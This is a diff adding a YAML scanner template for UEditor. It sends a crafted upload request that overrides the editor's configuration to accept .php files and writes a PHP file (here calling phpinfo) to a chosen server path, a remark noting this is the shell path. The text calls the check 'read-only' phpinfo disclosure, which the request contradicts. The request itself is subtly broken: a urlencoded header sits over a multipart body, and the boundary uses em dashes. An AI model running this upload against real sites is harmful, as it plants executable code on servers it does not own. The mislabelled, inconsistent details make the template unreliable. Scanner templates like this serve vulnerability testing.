@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2600
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /ueditor/php/action_upload.php?action=uploadimage&CONFIG[imagePathFormat]=ueditor/php/upload/fuck&CONFIG[imageMaxSize]=9999999&CONFIG[imageAllowFiles][]=.php&CONFIG[imageFieldName]=fuck
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      ———WebKitFormBoundaryDMmqvK6b3ncX4xxA
+      Content-Disposition: form-data; name="fuck"; filename="fuck.php"
+      Content-Type: application/octet-stream
+      <?php
+      phpinfo();
+      ?>
+      ———WebKitFormBoundaryDMmqvK6b3ncX4xxA—
+
+      shell路径由CONFIG[imagePathFormat]=ueditor/php/upload/fuck决定
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ueditor 编辑器漏洞总结
+    Description: |-
+      UEditor 是由百度「FEX前端研发团队」开发的所见即所得富文本web编辑器，具有轻量，可定制，注重用户体验等特点，开源基于MIT协议，允许自由使用和修改代码。 界面如下：
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: Ueditor 编辑器漏洞总结
+  en:
+    Name: Ueditor phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Ueditor
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/10c3d627b21acbb12e87ec31ac9f3e37
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
